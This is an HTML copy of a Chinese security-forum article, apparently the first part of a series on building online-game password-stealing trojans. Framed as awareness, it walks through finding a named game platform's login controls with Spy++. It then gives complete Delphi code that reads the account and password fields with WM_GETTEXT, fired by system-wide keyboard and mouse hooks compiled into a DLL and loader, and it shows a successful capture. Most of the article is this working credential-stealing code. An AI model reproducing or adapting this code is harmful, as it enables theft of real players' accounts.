@@ -1,0 +1,372 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>投稿文章：解密网游木马开发全记录（一）</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>投稿文章：解密网游木马开发全记录（一）</h1>
+
+<div class="meta">
+
+作者：5ecurity
+
+<br>
+
+发布时间：2018-02-10 10:58:33
+
+<br>
+
+浏览：10904
+
+&nbsp;&nbsp;
+
+评论：0
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">投稿文章：解密网游木马开发全记录（一）</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2018-02-10 10:58:33</span>
+<span class="meta_comments"><a href="articles-44159.html#comments">0</a></span>
+                        <span class="meta_author"><a href="members-profile-12025.html" title="5ecurity" rel="author" class="article-meta-data"><i class="fa fa-user"></i>5ecurity</a></span>
+                        <span class="meta_eyes">10904</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">解密网游木马开发全记录<br>
+<br>
+------WM_GETTEXT篇<br>
+<br>
+<br>
+<br>
+网络虚拟财产的安全越来越受到广大网民的关注，而黑客经常使用非法手段获取网游账号及密码进行非法盈利。为了揭露网游盗号的基本原理，我将给大家演示黑客是如何通过编程实现密码的截取与发送。也希望广大网民提高安全意识，免受盗号危害。<br>
+<br>
+首先通过分析可知，一个完整的木马产品包括如下几个功能：<br>
+<br>
+1、密码截取<br>
+<br>
+2、密码发送<br>
+<br>
+3、木马生成<br>
+<br>
+针对如上功能我们来逐一揭示如何用编程来实现。我这里就使用Delphi还实现各种功能，使用VC编程原理也一样，大家可以自己实践。<br>
+<br>
+首先是密码的截取，密码截取的方法有很多，常见的比如：<br>
+<br>
+1、发送WM_GETTEXT消息<br>
+<br>
+2、键盘击键记录<br>
+<br>
+3、内存读取<br>
+<br>
+4、封包截获等<br>
+<br>
+有针对性的比如：鼠标点击截图、窗体伪造钓鱼等。<br>
+<br>
+本系列教程主要讲解WM_GETTEXT消息、键盘击键记录、内存读取密码以及封包截获的基本原理及实现。这些方法是比较常见也是危害比较广泛的。分析上述各种方法，WM_GETTEXT消息的方法主要适用于对WINDOWS标准控件的密码截取；键盘击键记录则是针对键盘敲击的记录，适合固定键盘输入的情况；内存读取密码则应用比较广泛，适合大多数密码截取的情况，并且在外挂技术中也经常用到；封包截获则应用不是很广泛主要是因为截获的封包可能是加密过的，需要对加密机制进行解密才能获得密码。<br>
+<br>
+今天为我们以XX电竞平台为例给大家演示发送WM_GETTEXT消息密码截取的全部过程。在以后的章节里将逐一讲解其他密码截取方法和密码发送及木马生成技术。<br>
+<br>
+<br>
+<br>
+一、窗口分析<br>
+<br>
+<br>
+<br>
+首先分析XX电竞平台的登陆窗体。使用Spy++对窗体进行分析以获得我们所需要的控件信息。<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1802/1802090939fb038b25e79c4569.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1802/1802090939fb038b25e79c4569.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+如上图，首先可以得到主窗口类名是：#32770 (对话框)，窗口标题是：XX电竞平台。然后再查看账号和密码输入框的信息。<br>
+<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1802/180209093900174ce42689cae8.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1802/180209093900174ce42689cae8.png" class="size-full visible animated" width="480px"></a></div><br>
+账号输入框的类名是：ComboBox。记录下来这个信息，在截取密码的时候会用到。<br>
+<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1802/180209093926333db3c1d5ba54.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1802/180209093926333db3c1d5ba54.png" class="size-full visible animated" width="480px"></a></div><br>
+密码输入框的类名是：Edit。我们可以看到XX电竞平台登陆窗口的控件均是windows标准控件。因此采用发送WM_GETTEXT消息的方法是最简单的。<br>
+<br>
+将所获得信息总结如下：<br>
+<br>
+主窗口类名：#32770 (对话框)<br>
+<br>
+主窗口标题：XX电竞平台<br>
+<br>
+账号输入框的类名：ComboBox<br>
+<br>
+密码输入框的类名：Edit<br>
+<br>
+<br>
+<br>
+二、编程实现<br>
+<br>
+<br>
+<br>
+首先实现帐户密码截取功能。为了便于测试，我们将截取的密码打印在屏幕左上角。功能代码如下：<br>
+<br>
+procedure GetPassWord;<br>
+<br>
+var<br>
+<br>
+&nbsp;&nbsp;buffer:array[0..50] of char;<br>
+<br>
+&nbsp;&nbsp;Window,Number,PassWord:Longint;<br>
+<br>
+&nbsp;&nbsp;V:string;<br>
+<br>
+&nbsp;&nbsp;DC:HDC;<br>
+<br>
+begin<br>
+<br>
+&nbsp;&nbsp;V:='';<br>
+<br>
+//当前激活窗体&nbsp; &nbsp;获得当前窗口句柄<br>
+<br>
+&nbsp;&nbsp;Window:=GetForegroundWindow;<br>
+<br>
+//约束条件&nbsp;&nbsp;判断主窗口标题是否为“XX电竞平台”<br>
+<br>
+&nbsp;&nbsp;if FindWindow('#32770','XX电竞平台')=0 then exit;<br>
+<br>
+//取号码和密码句柄<br>
+<br>
+&nbsp;&nbsp;Number:=FindWindowEx(Window,0,'ComboBox',nil);<br>
+<br>
+&nbsp;&nbsp;if Number=0 then exit;<br>
+<br>
+&nbsp;&nbsp;PassWord:=FindWindowEx(Window,0,'Edit',nil);<br>
+<br>
+&nbsp;&nbsp;if PassWord=0 then exit;<br>
+<br>
+//取内容<br>
+<br>
+&nbsp;&nbsp;SendMessage(Number, $000D, 50, Integer(<a href="https://www.t00ls.com/space-uid-12089.html" target="_blank"><span style="color:#ED7E13">@buffer</span></a>));<br>
+<br>
+&nbsp;&nbsp;V:='number：'+ string(buffer);&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;<br>
+<br>
+&nbsp;&nbsp;SendMessage(PassWord, $000D, 50, Integer(<a href="https://www.t00ls.com/space-uid-12089.html" target="_blank"><span style="color:#ED7E13">@buffer</span></a>));<br>
+<br>
+&nbsp;&nbsp;V:=V+'&nbsp;&nbsp;password：'+ string(buffer);<br>
+<br>
+//写到屏幕上<br>
+<br>
+&nbsp;&nbsp;DC:=GetDC(0);<br>
+<br>
+&nbsp;&nbsp;TextOut(DC,100,100,Pchar(V),Length(V));<br>
+<br>
+&nbsp;&nbsp;ReleaseDC(0,DC);<br>
+<br>
+end;<br>
+<br>
+可以看出截取信息的代码十分简单，其原理就是使用SendMessage函数向子窗口发送WM_GETTEXT消息，$000D就是WM_GETTEXT的消息码。然后将消息返回的信息存放到buffer中，最后将其打印出来。<br>
+<br>
+但是在什么时候进行密码截取呢？如果过早截取则可能用户还没有输入信息或输入的信息不全。如果截取晚了则可能登陆窗口已经不存在了，这都会导致我们无法截获到账号和密码。因此我们使用HOOK技术来实现对鼠标和键盘的监听，也就是说在鼠标点击和键盘敲回车时才进行截取。<br>
+<br>
+<br>
+<br>
+首先声明键盘和鼠标钩子：<br>
+<br>
+var<br>
+<br>
+&nbsp;&nbsp;KeyHook,MouseHook:HHook;<br>
+<br>
+然后创建钩子回调函数。实现对监控键盘按回车和鼠标左击事件的监控。如果事件发生则马上进行密码截取。<br>
+<br>
+//键盘钩子回调函数<br>
+<br>
+function HookKey(Code:Integer;wParam:WPARAM;lParam:LPARAM):LRESULT;stdcall;<br>
+<br>
+begin&nbsp; &nbsp;{回车}&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;{键盘按键按下消息}<br>
+<br>
+&nbsp;&nbsp;if (wParam=13) and(((LParam shr 31)and 1)=0)&nbsp;&nbsp;then&nbsp;&nbsp;GetPassWord;<br>
+<br>
+&nbsp;&nbsp;Result:=CallNextHookEx(KeyHook,code,Wparam,lParam);<br>
+<br>
+end;<br>
+<br>
+<br>
+<br>
+//鼠标钩子回调函数 <br>
+<br>
+function HookMouse(iCode: Integer; wParam: WPARAM; lParam: LPARAM): LRESULT; stdcall; export;<br>
+<br>
+begin {鼠标左键按下消息}<br>
+<br>
+&nbsp;&nbsp;if wparam=$0201 then GetPassWord;<br>
+<br>
+&nbsp;&nbsp;Result := CallNextHookEx(MouseHook, iCode, wParam, lParam);<br>
+<br>
+end;<br>
+<br>
+回调函数写好后，就要些钩子挂起函数和钩子解除函数了，代码如下：<br>
+<br>
+//挂钩<br>
+<br>
+procedure HookOn;<br>
+<br>
+begin<br>
+<br>
+&nbsp;&nbsp;KeyHook:=SetWindowsHookEx(WH_KEYBOARD,@HookKey,HInstance,0);<br>
+<br>
+&nbsp;&nbsp;MouseHook:=SetWindowsHookEx(WH_mouse, @HookMouse, HInstance, 0);<br>
+<br>
+end;<br>
+<br>
+<br>
+<br>
+解除钩子函数如下：<br>
+<br>
+//脱钩<br>
+<br>
+procedure HookOff;<br>
+<br>
+begin<br>
+<br>
+&nbsp;&nbsp;UnHookWindowsHookEx(KeyHook);<br>
+<br>
+&nbsp;&nbsp;UnHookWindowsHookEx(MouseHook);<br>
+<br>
+end;<br>
+<br>
+有了上述代码就可以实现账号和密码的完美截取了。将上除代码编译成DLL文件。别忘了导出HookOn、HookOff两个函数以方便后面调用。<br>
+<br>
+//导出函数<br>
+<br>
+exports&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; <br>
+<br>
+&nbsp;&nbsp;HookOn,HookOff;<br>
+<br>
+编译成功后，钩子DLL就制作成功了。下面只要用一个程序来调用钩子DLL就好了。这就简单多了，代码如下：<br>
+<br>
+program&nbsp;&nbsp;Main;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;<br>
+<br>
+uses&nbsp;&nbsp;windows;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;<br>
+<br>
+var Msg : tMsg;<br>
+<br>
+procedure&nbsp;&nbsp;HookOn&nbsp;&nbsp;; stdcall; external 'hfhook.dll';<br>
+<br>
+procedure&nbsp;&nbsp;HookOff ; stdcall; external 'hfhook.dll';<br>
+<br>
+//主程序<br>
+<br>
+begin<br>
+<br>
+&nbsp;&nbsp;HookOn;<br>
+<br>
+&nbsp;&nbsp;while GetMessage(Msg, 0, 0, 0) do&nbsp;&nbsp;;<br>
+<br>
+&nbsp;&nbsp;HookOff;<br>
+<br>
+end.<br>
+<br>
+上除代码就是调用钩子dll中的两个导出函数，并在循环获取消息。编译好CallHook.exe和hfhook.dll后将两文件放到同一个文件夹下，运行测试一下，检验一下我们的劳动成果。<br>
+<br>
+<br>
+<br>
+先运行CallHook.exe，然后运行XX电竞平台客户端进行登陆。在点击登陆或按回车后会在桌面的左上角打印出帐户和密码。演示如下：<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1802/18020909407f32b7e34b48edcb.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1802/18020909407f32b7e34b48edcb.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+<br>
+<br>
+代码运行比较成功，本次教程基本已经完成了密码的截取，如有不够完美的地方大家可以自己完善。下次将给大家介绍键盘记录截取密码的原理及实现方法。</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Reverse-articles.html">逆向破解</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/01/20/25_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-12025.html"><span>5ecurity</span></a><span class="posts">18篇文章</span><span class="posts">59篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
